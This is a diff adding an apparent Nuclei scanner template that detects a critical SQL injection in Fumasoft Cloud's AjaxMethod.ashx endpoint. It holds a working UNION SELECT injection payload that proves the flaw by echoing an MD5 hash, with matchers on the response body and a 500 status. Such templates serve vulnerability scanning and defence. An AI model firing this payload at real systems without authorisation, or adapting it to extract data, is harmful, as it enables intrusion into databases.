@@ -1,0 +1,22 @@
+id: fumasoft-sqli
+info:
+  name: Fumasoft Cloud - SQL Injection
+  severity: critical
+  tags:
+  - fumasoft
+  - sqli
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/Ajax/AjaxMethod.ashx?action=getEmpByname&Name=Y''+union+select+substring(sys.fn_sqlvarbasetostr(HASHBYTES(''MD5'',''{{num}}'')),3,32)--'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - '{{md5(num)}}'
+  - type: status
+    status:
+    - 500
